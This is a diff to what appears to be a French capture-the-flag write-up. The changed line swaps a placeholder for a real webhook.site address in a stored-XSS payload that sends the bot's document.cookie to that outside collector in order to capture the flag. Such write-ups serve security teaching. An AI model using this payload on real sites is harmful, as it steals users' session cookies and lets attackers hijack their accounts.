@@ -17,7 +17,7 @@ utilisateur, ce qui exécute du JavaScript arbitraire dans *sa* session.
    du **bot** :
 
    ```html
-   <script>fetch('https://webhook.site/<id>?c='+encodeURIComponent(document.cookie))</script>
+   <script>fetch('https://webhook.site/68f5b676-248c-45d4-bb68-cd73cdeb63d8?c='+encodeURIComponent(document.cookie))</script>
    ```
 
 3. Le bot le rend et notre collecteur reçoit ses cookies — et le flag.
